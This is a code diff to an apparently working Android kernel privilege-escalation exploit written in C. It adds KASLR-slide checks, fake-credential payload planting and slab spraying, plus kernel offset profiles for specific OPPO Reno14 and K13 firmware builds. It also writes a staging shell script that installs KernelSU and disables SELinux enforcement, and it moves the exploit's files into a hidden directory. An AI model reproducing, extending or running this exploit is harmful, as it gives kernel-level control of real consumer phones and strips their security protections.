@@ -328,8 +328,9 @@ static int g_logfd = -1;
 
 static void log_open(void)
 {
-    g_logfd = open("/data/local/tmp/timer_last.log",
-                   O_WRONLY | O_CREAT | O_APPEND | O_CLOEXEC, 0644);
+    mkdir("/data/local/tmp/.rr", 0700);
+    g_logfd = open("/data/local/tmp/.rr/timer.log",
+                   O_WRONLY | O_CREAT | O_APPEND | O_CLOEXEC, 0600);
 }
 
 static void logf(const char *fmt, ...)
@@ -347,10 +348,7 @@ static void logf(const char *fmt, ...)
         n = (int)sizeof(buf) - 1;
     (void)write(STDOUT_FILENO, buf, (size_t)n);
     if (g_logfd >= 0)
-    {
         (void)write(g_logfd, buf, (size_t)n);
-        (void)fsync(g_logfd);
-    }
 }
 
 static int wr(const char *p, const char *s)
@@ -1039,8 +1037,10 @@ static void run_target(void)
 
 static int wait_zombie(pid_t pid, siginfo_t *si)
 {
+    /* 0.2ms x 25000 = bounded 5s wait (was 20s). Healthy zombie
+     * arrival is sub-second; a longer wait only hides a stuck victim. */
     struct timespec pause = {.tv_nsec = 200000};
-    for (int i = 0; i < 100000; i++)
+    for (int i = 0; i < 25000; i++)
     {
         memset(si, 0, sizeof(*si));
         if (waitid(P_PID, (id_t)pid, si, WEXITED | WNOHANG | WNOWAIT))
@@ -1067,12 +1067,29 @@ static void park_forever(const char *why)
         pause();
 }
 
-static void build_payload(unsigned char *buf, size_t off,
-                          unsigned long long parent, unsigned long long target)
+static int slide_sane(unsigned long long slide)
 {
+    /* KASLR slide is a multiple of the 2MiB text alignment and
+     * bounded well under the VA39 kernel span (real slides seen
+     * up to ~0x284ac00000). A misaligned slide means the
+     * assumed static block is wrong; refuse to derive addresses
+     * from it instead of planting garbage into live kernel data. */
+    if (!slide || (slide & 0x1fffffULL))
+        return 0;
+    if (slide >= 0x4000000000ULL)
+        return 0;
+    return 1;
+}
+
+static int build_payload(unsigned char *buf, size_t off,
+                         unsigned long long parent, unsigned long long target)
+{
+    if (off + 0x18 > SOCKBUF)
+        return -1;
     memset(buf, 0, SOCKBUF);
     *(unsigned long long *)(buf + off + 0x00) = parent;
     *(unsigned long long *)(buf + off + 0x10) = target;
+    return 0;
 }
 
 static void write_ksu_script(void)
@@ -1081,7 +1098,7 @@ static void write_ksu_script(void)
         "#!/system/bin/sh\n"
         "echo \"[ksu] start uid=$(id -u) selinux=$(getenforce)\"\n"
         "grep -E '^(Cap|Seccomp)' /proc/self/status\n"
-        "PREF=$(cat /data/local/tmp/realroot_preferred_pkg 2>/dev/null | tr -d '\\r\\n')\n"
+        "PREF=$(cat /data/local/tmp/.rr/preferred_pkg 2>/dev/null | tr -d '\\r\\n')\n"
         "PKGS=\"$PREF me.weishu.kernelsu com.rifsxd.ksunext com.sukisu.ultra com.sukisu.nova com.resukisu.resukisu org.rouyashiki.yukisu\"\n"
         "KMI=android14-6.1\n"
         "KSUD=''\n"
@@ -1168,10 +1185,10 @@ static void write_ksu_script(void)
         "if [ -z \"$KSUD\" ] && [ -n \"$APK\" ] && "
         "command -v unzip >/dev/null 2>&1; then\n"
         "  for e in lib/arm64-v8a/libksud.so lib/arm64/libksud.so; do\n"
-        "    unzip -p \"$APK\" \"$e\" > /data/local/tmp/libksud.so 2>/dev/null\n"
-        "    if [ -s /data/local/tmp/libksud.so ]; then\n"
-        "      chmod 755 /data/local/tmp/libksud.so\n"
-        "      KSUD=/data/local/tmp/libksud.so\n"
+        "    unzip -p \"$APK\" \"$e\" > /data/local/tmp/.rr/libksud.so 2>/dev/null\n"
+        "    if [ -s /data/local/tmp/.rr/libksud.so ]; then\n"
+        "      chmod 755 /data/local/tmp/.rr/libksud.so\n"
+        "      KSUD=/data/local/tmp/.rr/libksud.so\n"
         "      break\n"
         "    fi\n"
         "  done\n"
@@ -1240,14 +1257,15 @@ static void write_ksu_script(void)
         "fi\n"
         "echo 0 > /sys/fs/selinux/enforce 2>/dev/null\n"
         "echo \"[ksu] enforce=$(getenforce)\"\n";
-    int fd = open("/data/local/tmp/realroot_stage.sh",
-                  O_WRONLY | O_CREAT | O_TRUNC, 0755);
+    mkdir("/data/local/tmp/.rr", 0700);
+    int fd = open("/data/local/tmp/.rr/stage.sh",
+                  O_WRONLY | O_CREAT | O_TRUNC, 0700);
 
     if (fd < 0)
         return;
     (void)!write(fd, script, sizeof(script) - 1);
     close(fd);
-    (void)chmod("/data/local/tmp/realroot_stage.sh", 0755);
+    (void)chmod("/data/local/tmp/.rr/stage.sh", 0700);
 }
 
 static int read_panic_on_warn(void)
@@ -1281,7 +1299,7 @@ static int stage_write(unsigned long long target, int mode,
 {
     struct plant_res r;
 
-    for (int attempt = 1; attempt <= 5; attempt++)
+    for (int attempt = 1; attempt <= 3; attempt++)
     {
         memset(&r, 0, sizeof(r));
         logf("[+] stage %s target=%#llx mode=%s attempt=%d\n", what, target,
@@ -1544,6 +1562,19 @@ static void run_plant(unsigned long long target, int tag, int mode,
     }
     slab_pfn = pfn & ~((1ULL << SLAB_ORDER) - 1);
     g_slide = site0 - STATIC_TIMER_SITE;
+    if (!slide_sane(g_slide))
+    {
+        /* Assumed static block is wrong (or known-slide env is stale
+         * for this boot). Refuse to plant: derived statics would be
+         * off by megabytes into live kernel data. */
+        trace_stop();
+        kill(T, SIGKILL);
+        waitpid(T, NULL, 0);
+        logf("[-] plant%d insane slide=%#llx (site0=%#llx static=%#llx); refusing to plant\n",
+             tag, g_slide, site0, STATIC_TIMER_SITE);
+        g_slide = 0;
+        return;
+    }
 
     {
         size_t off = (size_t)((V & SLAB_OFF_MASK) + 0x78);
@@ -1600,7 +1631,18 @@ static void run_plant(unsigned long long target, int tag, int mode,
                 res->retry = 1;
                 return;
             }
-            build_payload(payload, off, V + 0x78 + FAKE_CRED_OFF, target);
+            if (build_payload(payload, off, V + 0x78 + FAKE_CRED_OFF, target) ||
+                cb + 0xb0 > SLAB_SIZE)
+            {
+                logf("[-] plant%d payload out of bounds (off=%#zx); retryable\n",
+                     tag, off);
+                kill(T, SIGKILL);
+                waitpid(T, NULL, 0);
+                free(payload);
+                payload = NULL;
+                res->retry = 1;
+                return;
+            }
             c[0] = 0x0000000000000001ULL;
             c[1] = 0;
             c[2] = 0;
@@ -1625,9 +1667,16 @@ static void run_plant(unsigned long long target, int tag, int mode,
             logf("[+] plant%d fake cred node=%#zx cb=%#zx blob=%#zx "
                  "sec=%#llx\n", tag, off, cb, blob, page + blob);
         }
-        else
+        else if (build_payload(payload, off, 0, target))
         {
-            build_payload(payload, off, 0, target);
+            logf("[-] plant%d payload out of bounds (off=%#zx); retryable\n",
+                 tag, off);
+            kill(T, SIGKILL);
+            waitpid(T, NULL, 0);
+            free(payload);
+            payload = NULL;
+            res->retry = 1;
+            return;
         }
         slab_usage("pre-exec");
         logf("[+] plant%d mode=%s V=%#llx node=%#llx fake=%#llx target=%#llx "
@@ -1675,8 +1724,12 @@ static void run_plant(unsigned long long target, int tag, int mode,
         for (int i = 0; i < SPRAY_THREADS; i++)
             pthread_join(th[i], NULL);
         trace_stop();
-        logf("[-] plant%d no zombie; holding child\n", tag);
-        g_held++;
+        logf("[-] plant%d no zombie; killing and retrying\n", tag);
+        kill(T, SIGKILL);
+        waitpid(T, NULL, 0);
+        sleep(1);
+        res->retry = 1;
+        free(payload);
         return;
     }
     logf("[+] plant%d target=%d etid=%d zombie code=%d status=%d\n",
@@ -1699,8 +1752,12 @@ static void run_plant(unsigned long long target, int tag, int mode,
             free(payload);
             return;
         }
-        logf("[-] plant%d reap status not SIGKILL; holding zombie\n", tag);
+        logf("[-] plant%d reap status not SIGKILL; zombie held (retryable)\n", tag);
+        /* Never reap a non-SIGKILL zombie blindly: its timer state is
+         * unknown. Hold it, but do not park the whole run yet. */
         g_held++;
+        res->retry = 1;
+        free(payload);
         return;
     }
     atomic_store(&g_burst, 1);
@@ -1708,7 +1765,9 @@ static void run_plant(unsigned long long target, int tag, int mode,
     long t1 = now_ms();
     int hit = 0;
 
-    while (!hit && now_ms() - t1 < 15000)
+    /* Healthy bursts hit in 40-450ms. 4s is generous headroom and
+     * keeps a missed burst from stalling the run for 15s/attempt. */
+    while (!hit && now_ms() - t1 < 4000)
     {
         for (int cpu = 0; cpu < 8 && !hit; cpu++)
         {
@@ -1756,6 +1815,9 @@ static void run_plant(unsigned long long target, int tag, int mode,
          */
         logf("[-] plant%d burst missed; holding zombie (retryable)\n", tag);
         g_held++;
+        /* Brief settle before a fresh victim so slab/timer state from
+         * the missed attempt is not immediately re-touched. */
+        sleep(1);
         res->retry = 1;
         free(payload);
         return;
@@ -2015,7 +2077,7 @@ static int wait_child_main(const char *mode)
         if (w == 0)
         {
             char *const av[] = {(char *)"sh",
-                                (char *)"/data/local/tmp/realroot_stage.sh", NULL};
+                                (char *)"/data/local/tmp/.rr/stage.sh", NULL};
             long sg, su;
             uid_t ru = 0, eu = 0, suid = 0;
             int se;
@@ -2521,6 +2583,68 @@ static const struct target_profile profile_gt7_1702 = {
     NULL,                   /* device_match: any device                */
 };
 
+/*
+ * OPPO Reno14 5G (CPH2737) ColorOS 17 -
+ *   Linux 6.1.157-android14-11-o-gad1c2d96acb2, 4K pages.
+ *
+ * Derived with tools/derive_profile.py from the stock boot.img
+ * (LZ4-legacy kernel). Same MediaTek GKI family as
+ * profile_p4_1300 / profile_gt7_a16; selinux_state differs,
+ * timer/copy/task sites are this kernel's own. Verified from
+ * IKCONFIG: VA_BITS=39, integrity immediately before selinux.
+ * Pre-fix at begin_new_exec+0x6ac. Verify with target, then
+ * probe, then leak before fake.
+ */
+static const struct target_profile profile_reno14_cos17 = {
+    "reno14-cos17",
+    "6.1.157-android14-11-o-gad1c2d96acb2",
+    4096UL, 12, 1, 8192UL,
+    0xffffffc00859ab50ULL,  /* static_timer_site: do_timer_create+0xa8 */
+    0x19ab50ULL,            /* timer_site_low21                        */
+    0xffffffc00a27cf28ULL,  /* selinux_state_static                    */
+    0xffffffc00a02b2c8ULL,  /* panic_on_warn_static                    */
+    0x1cbf9cULL,            /* copy_process_low21                      */
+    0xffffffc00a050d40ULL,  /* root_user_static                        */
+    0xffffffc00a050ab0ULL,  /* init_user_ns_static                     */
+    0xffffffc00a0525c8ULL,  /* init_ucounts_static                     */
+    0xffffffc00a052060ULL,  /* init_groups_static                      */
+    0xffffff0000000000ULL,  /* linear_min                              */
+    0xffffffffffffffffULL,  /* linear_max (widened, VA_BITS=39)        */
+    0x1cc0fcULL,            /* task_alloc_site_low21: copy_process+0x160 */
+    0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    NULL,                   /* device_match: any device                */
+};
+
+/*
+ * OPPO K13 (CPH2729) build 17.0.1.200 -
+ *   Linux 6.1.157-android14-11-o-gfa18a61ca1b1, 4K pages.
+ *
+ * Same kernel image as profile_gt6_1701 (verified field-for-field
+ * by derivation from the K13 boot.img): every offset identical,
+ * only the label differs so the profile reads k13-1701 on K13
+ * hardware instead of gt6-1701. device_match pins it ahead of
+ * the generic gt6t/gt6 match for the same kernel string.
+ */
+static const struct target_profile profile_k13_1701 = {
+    "k13-1701",
+    "6.1.157-android14-11-o-gfa18a61ca1b1",
+    4096UL, 12, 1, 8192UL,
+    0xffffffc00844bc68ULL,  /* static_timer_site: do_timer_create+0xa8 */
+    0x04bc68ULL,            /* timer_site_low21                        */
+    0xffffffc00a29bda0ULL,  /* selinux_state_static                    */
+    0xffffffc00a04b2c8ULL,  /* panic_on_warn_static                    */
+    0x1ec5ccULL,            /* copy_process_low21                      */
+    0xffffffc00a070d40ULL,  /* root_user_static                        */
+    0xffffffc00a070ab0ULL,  /* init_user_ns_static                     */
+    0xffffffc00a0725c8ULL,  /* init_ucounts_static                     */
+    0xffffffc00a072060ULL,  /* init_groups_static                      */
+    0xffffff0000000000ULL,  /* linear_min                              */
+    0xffffffc000000000ULL,  /* linear_max                              */
+    0x1ec72cULL,            /* task_alloc_site_low21: copy_process+0x160 */
+    0x12c0ULL,              /* task_alloc_bytes (fallback only)        */
+    "CPH2729",              /* device_match: K13 ro.product.model prefix */
+};
+
 static const struct target_profile *const g_profiles[] = {
     &profile_p3pro_1300,
     &profile_gt6t_1200,
@@ -2536,6 +2660,8 @@ static const struct target_profile *const g_profiles[] = {
     &profile_p3ultra_1702,
     &profile_p3_1701,
     &profile_gt7_1702,
+    &profile_reno14_cos17,
+    &profile_k13_1701,
 };
 
 #define NPROFILES (sizeof(g_profiles) / sizeof(g_profiles[0]))
@@ -2556,16 +2682,54 @@ static void detect_target(void)
     if (__system_property_get("ro.product.device", dev) > 0 && dev[0])
         snprintf(g_device, sizeof(g_device), "%s", dev);
 
+    /* OPPO reports the CPH model in ro.product.model, not .device.
+     * Keep both so device_match pins work on either convention. */
+    {
+        char model[PROP_VALUE_MAX];
+
+        model[0] = '\0';
+        if (__system_property_get("ro.product.model", model) > 0 && model[0])
+        {
+            size_t dl = strlen(g_device), ml = strlen(model);
+
+            if (dl && ml && strncmp(g_device, model, dl < ml ? dl : ml) != 0)
+            {
+                /* different strings: append for the device log line */
+                if (dl + 1 + ml < sizeof(g_device))
+                {
+                    g_device[dl] = '/';
+                    strcpy(g_device + dl + 1, model);
+                }
+            }
+            else if (!dl)
+            {
+                snprintf(g_device, sizeof(g_device), "%s", model);
+            }
+        }
+    }
+
     /*
      * Two passes: a profile pinned to this device wins over a generic one
      * with the same kernel string (several phones share one GKI Image).
+     * The pin matches as a prefix of ro.product.device (RE6xxx style)
+     * or of ro.product.model (CPHxxxx style on OPPO), either of which
+     * may be present in g_device ("device/model").
      */
     for (i = 0; i < NPROFILES; i++)
     {
-        if (g_profiles[i]->device_match && g_device[0] &&
-            !strncmp(g_profiles[i]->device_match, g_device,
-                     strlen(g_profiles[i]->device_match)) &&
-            strstr(g_kernel, g_profiles[i]->kernel_match))
+        const char *pin = g_profiles[i]->device_match;
+        const char *slash;
+        int hit = 0;
+
+        if (!pin || !g_device[0] ||
+            !strstr(g_kernel, g_profiles[i]->kernel_match))
+            continue;
+        if (!strncmp(pin, g_device, strlen(pin)))
+            hit = 1;
+        slash = strchr(g_device, '/');
+        if (!hit && slash && !strncmp(pin, slash + 1, strlen(pin)))
+            hit = 1;
+        if (hit)
         {
             g_tgt = g_profiles[i];
             break;
@@ -2840,8 +3004,10 @@ int main(int argc, char **argv)
         unsigned long long known_base = parse_ull_env("FPS_KNOWN_BASE");
         unsigned long long known_slide = parse_ull_env("FPS_KNOWN_SLIDE");
 
-        if (known_slide)
+        if (known_slide && slide_sane(known_slide))
             g_slide = known_slide;
+        else if (known_slide)
+            logf("[!] ignoring insane FPS_KNOWN_SLIDE=%#llx\n", known_slide);
         if (known_base && !(known_base & (PAGE - 1)) &&
             known_base >= LINEAR_MIN && known_base <= LINEAR_MAX)
         {
